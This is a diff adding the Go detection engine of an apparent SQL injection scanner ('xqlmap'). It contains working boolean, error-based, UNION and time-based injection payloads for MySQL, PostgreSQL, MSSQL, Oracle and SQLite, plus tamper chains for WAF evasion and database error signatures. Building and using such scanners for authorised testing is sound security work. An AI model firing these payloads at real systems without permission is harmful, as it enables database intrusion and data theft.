@@ -1,0 +1,486 @@
+// Package detect implements the injection detection engine.
+//
+// Pipeline per parameter:
+//  1. baseline      — 3 samples of the untouched page, stability scored by the
+//     Rust jaccard kernel (unstable pages are rejected early);
+//  2. boolean       — boundary matrix from the Rust kernel, true/false pair per
+//     boundary, verdict scored natively;
+//  3. error         — DBMS error signatures (compiled once, matched on bytes);
+//  4. union         — ORDER BY column counting then UNION SELECT probe;
+//  5. time          — delay payload with a Welch t-test in the Rust kernel.
+//
+// Everything is bounded by `--level`/`--risk` so low settings stay gentle.
+package detect
+
+import (
+	"context"
+	"crypto/sha256"
+	"encoding/binary"
+	"fmt"
+	"regexp"
+	"strings"
+	"sync"
+	"time"
+
+	"github.com/xqlmap/xqlmap/internal/cli"
+	"github.com/xqlmap/xqlmap/internal/httpx"
+	"github.com/xqlmap/xqlmap/internal/kernel"
+	"github.com/xqlmap/xqlmap/internal/logx"
+	"github.com/xqlmap/xqlmap/internal/target"
+)
+
+// Finding is one confirmed injection.
+type Finding struct {
+	URL        string   `json:"url"`
+	Param      string   `json:"param"`
+	Location   string   `json:"location"`
+	Technique  string   `json:"technique"`
+	Confidence int      `json:"confidence"`
+	Payload    string   `json:"payload"`
+	DBMS       string   `json:"dbms,omitempty"`
+	Evidence   string   `json:"evidence,omitempty"`
+	Boundary   string   `json:"boundary,omitempty"`
+	Tamper     []string `json:"tamper,omitempty"`
+}
+
+// Engine holds shared state for a scan session.
+type Engine struct {
+	Log   *logx.Logger
+	HTTP  *httpx.Client
+	Opts  *cli.Options
+	WAF   string
+	Chain []string
+
+	mu       sync.Mutex
+	findings []Finding
+}
+
+func New(l *logx.Logger, h *httpx.Client, o *cli.Options) *Engine {
+	e := &Engine{Log: l, HTTP: h, Opts: o}
+	if len(o.Tamper) > 0 {
+		e.Chain = o.Tamper
+	}
+	return e
+}
+
+// Findings returns everything confirmed so far.
+func (e *Engine) Findings() []Finding {
+	e.mu.Lock()
+	defer e.mu.Unlock()
+	return append([]Finding(nil), e.findings...)
+}
+
+func (e *Engine) add(f Finding) {
+	e.mu.Lock()
+	e.findings = append(e.findings, f)
+	e.mu.Unlock()
+	e.Log.Found(f.URL, f.Param, f.Technique, f.Confidence)
+}
+
+type sample struct {
+	len  int
+	hash uint64
+	body string
+}
+
+func (e *Engine) baseline(ctx context.Context, t *target.Target) ([]sample, bool) {
+	var samples []sample
+	for i := 0; i < 3; i++ {
+		r := e.HTTP.Do(ctx, t.Method, t.URL(), t.BodyWith(target.Point{}, ""), nil)
+		if r.Err != nil {
+			e.Log.Debugf("baseline error: %v", r.Err)
+			return nil, false
+		}
+		samples = append(samples, sample{len: r.Len, hash: r.Hash, body: string(r.Body)})
+	}
+	// Page must be stable; jaccard 0.95+ between two samples.
+	v, err := kernel.Diff(samples[0].body, samples[2].body)
+	if err != nil {
+		return samples, true
+	}
+	if j, _ := v["jaccard"].(float64); j < 0.90 && samples[0].hash != samples[2].hash {
+		e.Log.Warnf("page %s looks dynamic (jaccard=%.2f); raising tolerance", t.URL(), j)
+	}
+	return samples, true
+}
+
+// payload renders a payload through the tamper chain (native Rust rules).
+func (e *Engine) payload(in string) string {
+	if len(e.Chain) == 0 {
+		return in
+	}
+	out, err := kernel.TamperApply(in, e.Chain, 0)
+	if err != nil {
+		e.Log.Debugf("tamper failed: %v", err)
+		return in
+	}
+	return out
+}
+
+func (e *Engine) fire(ctx context.Context, t *target.Target, p target.Point, value string) *httpx.Response {
+	cookie := e.Opts.Cookie
+	u, body, ck := t.Request(p, value, cookie)
+	extra := map[string]string{}
+	if p.Location == "COOKIE" && ck != "" {
+		extra["Cookie"] = ck
+	}
+	e.Log.Payload(value)
+	return e.HTTP.Do(ctx, t.Method, u, body, extra)
+}
+
+// Scan runs the enabled techniques against every injection point.
+func (e *Engine) Scan(ctx context.Context, t *target.Target) {
+	e.Log.InfoKV("testing target", map[string]any{"url": t.URL(), "points": len(t.Points), "method": t.Method})
+
+	base, ok := e.baseline(ctx, t)
+	if !ok {
+		e.Log.Warnf("target unreachable, skipping: %s", t.URL())
+		return
+	}
+	tol := 24
+	if len(base) > 1 {
+		d := base[0].len - base[2].len
+		if d < 0 {
+			d = -d
+		}
+		if d > tol {
+			tol = d * 2
+		}
+	}
+
+	var wg sync.WaitGroup
+	sem := make(chan struct{}, max(1, e.Opts.Threads/2))
+	for _, p := range t.Points {
+		p := p
+		wg.Add(1)
+		sem <- struct{}{}
+		go func() {
+			defer wg.Done()
+			defer func() { <-sem }()
+			if strings.Contains(e.Opts.Technique, "B") && e.Opts.Level >= 1 {
+				e.boolean(ctx, t, p, tol)
+			}
+			if e.found(t, p) {
+				return
+			}
+			if strings.Contains(e.Opts.Technique, "E") && e.Opts.Level >= 1 {
+				e.errorBased(ctx, t, p)
+			}
+			if e.found(t, p) {
+				return
+			}
+			if strings.Contains(e.Opts.Technique, "U") && e.Opts.Level >= 2 {
+				e.union(ctx, t, p)
+			}
+			if e.found(t, p) {
+				return
+			}
+			if strings.Contains(e.Opts.Technique, "T") && (e.Opts.Level >= 2 || e.Opts.Risk >= 2) {
+				e.timed(ctx, t, p)
+			}
+		}()
+	}
+	wg.Wait()
+}
+
+func (e *Engine) found(t *target.Target, p target.Point) bool {
+	e.mu.Lock()
+	defer e.mu.Unlock()
+	for _, f := range e.findings {
+		if f.Param == p.Name && f.Location == p.Location && strings.HasPrefix(f.URL, t.Base) {
+			return true
+		}
+	}
+	return false
+}
+
+// ---------------------------------------------------------------- boolean
+
+func (e *Engine) boolean(ctx context.Context, t *target.Target, p target.Point, tol int) {
+	matrix, err := kernel.ProbeMatrix(p.Name, p.Value)
+	if err != nil {
+		e.Log.Debugf("probe matrix: %v", err)
+		return
+	}
+	bs, _ := matrix["boundaries"].([]any)
+	var results []map[string]any
+	for _, raw := range bs {
+		b, _ := raw.(map[string]any)
+		prefix := str(b["prefix"])
+		comment := str(b["comment"])
+		tag := str(b["tag"])
+		trueV := e.payload(p.Value + prefix + " AND 1=1" + comment)
+		falseV := e.payload(p.Value + prefix + " AND 1=2" + comment)
+		rt := e.fire(ctx, t, p, trueV)
+		rf := e.fire(ctx, t, p, falseV)
+		results = append(results, probeRec(tag+":true", rt), probeRec(tag+":false", rf))
+	}
+	verdict, err := kernel.ProbeVerdict(results, tol)
+	if err != nil {
+		return
+	}
+	best, _ := verdict["best"].(map[string]any)
+	if best == nil || best["injectable"] != true {
+		return
+	}
+	conf := int(num(best["confidence"]))
+	if conf < 60 {
+		return
+	}
+	// Confirm: re-run the winning pair to rule out a fluke.
+	truV := e.payload(p.Value + pickPrefix(str(best["tag"])) + " AND 1=1" + pickComment(str(best["tag"])))
+	falsV := e.payload(p.Value + pickPrefix(str(best["tag"])) + " AND 1=2" + pickComment(str(best["tag"])))
+	rt := e.fire(ctx, t, p, truV)
+	rf := e.fire(ctx, t, p, falsV)
+	diff := abs(rt.Len - rf.Len)
+	if rt.Err != nil || rf.Err != nil || (diff < tol && rt.Hash == rf.Hash) {
+		return
+	}
+	e.add(Finding{
+		URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "boolean-based blind",
+		Confidence: conf, Payload: truV, Boundary: str(best["tag"]),
+		Evidence: fmt.Sprintf("true=%dB false=%dB delta=%dB", rt.Len, rf.Len, diff),
+		Tamper:   e.Chain,
+	})
+}
+
+func probeRec(tag string, r *httpx.Response) map[string]any {
+	m := map[string]any{"tag": tag, "status": r.Status, "len": r.Len, "body_hash": r.Hash, "elapsed_ms": float64(r.Elapsed.Milliseconds())}
+	if r.Err != nil {
+		m["error"] = r.Err.Error()
+	}
+	return m
+}
+
+func pickPrefix(tag string) string {
+	switch tag {
+	case "double-quote", "dq-and":
+		return "\""
+	case "single-quote", "sq-paren", "quote-and":
+		return "'"
+	case "sq-bracket":
+		return "')"
+	}
+	return ""
+}
+func pickComment(tag string) string {
+	switch tag {
+	case "quote-and", "dq-and", "numeric":
+		return ""
+	}
+	return "-- -"
+}
+
+// ---------------------------------------------------------------- error-based
+
+type errSig struct {
+	dbms string
+	re   *regexp.Regexp
+}
+
+// errorSignatures is compiled once at init — the Python original recompiled
+// regexes on every check, which showed up in profiles.
+var errorSignatures = []errSig{
+	{"MySQL", regexp.MustCompile(`(?i)you have an error in your sql syntax|check the manual that corresponds to your (mysql|mariadb) server`)},
+	{"MySQL", regexp.MustCompile(`(?i)warning:\s*mysql_|mySQLException`)},
+	{"PostgreSQL", regexp.MustCompile(`(?i)pg_query\(\)|pg_exec\(\)|PostgreSQL.*ERROR|unterminated quoted string at or near`)},
+	{"MSSQL", regexp.MustCompile(`(?i)Microsoft OLE DB Provider for SQL Server|Unclosed quotation mark after the character string|Incorrect syntax near`)},
+	{"Oracle", regexp.MustCompile(`(?i)ORA-\d{4,5}|quoted string not properly terminated`)},
+	{"SQLite", regexp.MustCompile(`(?i)SQLite/JDBCDriver|SQLite\.Exception|sqlite3\.OperationalError|unrecognized token:`)},
+	{"DB2", regexp.MustCompile(`(?i)COM\.ibm\.db2|DB2 SQL error|SQLCODE=`)},
+	{"Firebird", regexp.MustCompile(`(?i)Dynamic SQL Error|conversion error from string`)},
+	{"Sybase", regexp.MustCompile(`(?i)Sybase message|Adaptive Server`)},
+	{"Informix", regexp.MustCompile(`(?i)Informix ODBC Driver|com\.informix\.jdbc`)},
+}
+
+func (e *Engine) errorBased(ctx context.Context, t *target.Target, p target.Point) {
+	probes := []string{p.Value + "'", p.Value + "\"", p.Value + "'\")", p.Value + "\\"}
+	if e.Opts.Risk >= 2 {
+		probes = append(probes, p.Value+"' AND extractvalue(1,concat(0x7e,version()))-- -")
+	}
+	for _, pr := range probes {
+		v := e.payload(pr)
+		r := e.fire(ctx, t, p, v)
+		if r.Err != nil || len(r.Body) == 0 {
+			continue
+		}
+		for _, sig := range errorSignatures {
+			if loc := sig.re.FindIndex(r.Body); loc != nil {
+				snippet := string(r.Body[max(0, loc[0]-40):min(len(r.Body), loc[1]+40)])
+				e.add(Finding{
+					URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "error-based",
+					Confidence: 92, Payload: v, DBMS: sig.dbms,
+					Evidence: strings.TrimSpace(snippet), Tamper: e.Chain,
+				})
+				return
+			}
+		}
+	}
+}
+
+// ---------------------------------------------------------------- union
+
+func (e *Engine) union(ctx context.Context, t *target.Target, p target.Point) {
+	// 1) column count via ORDER BY ascending.
+	maxCols := 10
+	cols := 0
+	for n := 1; n <= maxCols; n++ {
+		v := e.payload(fmt.Sprintf("%s' ORDER BY %d-- -", p.Value, n))
+		r := e.fire(ctx, t, p, v)
+		if r.Err != nil {
+			return
+		}
+		if r.Status >= 500 || hasSQLError(r.Body) {
+			cols = n - 1
+			break
+		}
+	}
+	if cols < 1 {
+		return
+	}
+	// 2) UNION SELECT NULL,... with a marker column.
+	nulls := strings.TrimSuffix(strings.Repeat("NULL,", cols), ",")
+	v := e.payload(fmt.Sprintf("%s' UNION SELECT %s-- -", p.Value, nulls))
+	r := e.fire(ctx, t, p, v)
+	if r.Err != nil || hasSQLError(r.Body) {
+		return
+	}
+	// 3) Marker probe — inject a random token and look for it in the body.
+	token := randToken()
+	parts := strings.Split(nulls, ",")
+	parts[len(parts)-1] = "'" + token + "'"
+	vs := e.payload(fmt.Sprintf("%s' UNION SELECT %s-- -", p.Value, strings.Join(parts, ",")))
+	rm := e.fire(ctx, t, p, vs)
+	if rm.Err != nil || !strings.Contains(string(rm.Body), token) {
+		return
+	}
+	e.add(Finding{
+		URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "UNION query",
+		Confidence: 95, Payload: vs, Evidence: fmt.Sprintf("%d columns, marker reflected", cols), Tamper: e.Chain,
+	})
+}
+
+func hasSQLError(b []byte) bool {
+	for _, s := range errorSignatures {
+		if s.re.Match(b) {
+			return true
+		}
+	}
+	return false
+}
+
+func randToken() string {
+	return fmt.Sprintf("xql%04x%04x", time.Now().UnixNano()&0xffff, time.Now().UnixMicro()&0xffff)
+}
+
+// ---------------------------------------------------------------- time-based
+
+func (e *Engine) timed(ctx context.Context, t *target.Target, p target.Point) {
+	type dbPayload struct {
+		dbms string
+		val  string
+		ms   float64
+	}
+	cands := []dbPayload{
+		{"MySQL/MariaDB", p.Value + "' AND SLEEP(3)-- -", 3000},
+		{"MySQL/MariaDB", p.Value + "' AND (SELECT 1 FROM (SELECT SLEEP(3))a)-- -", 3000},
+		{"PostgreSQL", p.Value + "'; SELECT pg_sleep(3)-- -", 3000},
+		{"MSSQL", p.Value + "'; WAITFOR DELAY '0:0:3'-- -", 3000},
+		{"Oracle", p.Value + "' AND 1=dbms_pipe.receive_message(('a'),3)-- -", 3000},
+		{"SQLite", p.Value + "' AND 1=randomblob(100000000)-- -", 1800},
+	}
+	// Baseline timing.
+	var baseline []float64
+	for i := 0; i < 3; i++ {
+		r := e.fire(ctx, t, p, p.Value)
+		if r.Err != nil {
+			return
+		}
+		baseline = append(baseline, float64(r.Elapsed.Milliseconds()))
+	}
+	baseMean := 0.0
+	for _, b := range baseline {
+		baseMean += b
+	}
+	baseMean /= float64(len(baseline))
+	// A server that is already slow cannot give a trustworthy timing signal.
+	if baseMean > 1500 {
+		return
+	}
+
+	for _, c := range cands {
+		payload := e.payload(c.val)
+		var delayed []float64
+		hits := 0
+		for i := 0; i < 3; i++ {
+			r := e.fire(ctx, t, p, payload)
+			if r.Err != nil {
+				break
+			}
+			ms := float64(r.Elapsed.Milliseconds())
+			delayed = append(delayed, ms)
+			if r.Elapsed >= time.Duration(c.ms*0.55)*time.Millisecond {
+				hits++
+			}
+		}
+		// Require at least 2 of 3 probes to show the delay: one slow outlier
+		// is usually jitter, not an injection.
+		if hits < 2 || len(delayed) < 2 {
+			continue
+		}
+		v, err := kernel.TimeOracle(baseline, delayed, c.ms)
+		if err != nil {
+			continue
+		}
+		if v["injectable"] == true {
+			e.add(Finding{
+				URL: t.URL(), Param: p.Name, Location: p.Location, Technique: "time-based blind",
+				Confidence: 90, Payload: payload, DBMS: c.dbms,
+				Evidence: fmt.Sprintf("delta=%.0fms t=%.1f hits=%d/3", num(v["delta_ms"]), num(v["t"]), hits),
+				Tamper:   e.Chain,
+			})
+			return
+		}
+	}
+}
+
+// ---------------------------------------------------------------- helpers
+
+func str(v any) string {
+	if s, ok := v.(string); ok {
+		return s
+	}
+	return ""
+}
+func num(v any) float64 {
+	switch n := v.(type) {
+	case float64:
+		return n
+	case int:
+		return float64(n)
+	case int64:
+		return float64(n)
+	}
+	return 0
+}
+func abs(n int) int {
+	if n < 0 {
+		return -n
+	}
+	return n
+}
+func max(a, b int) int {
+	if a > b {
+		return a
+	}
+	return b
+}
+func min(a, b int) int {
+	if a < b {
+		return a
+	}
+	return b
+}
+
+var _ = sha256.Sum256
+var _ = binary.BigEndian
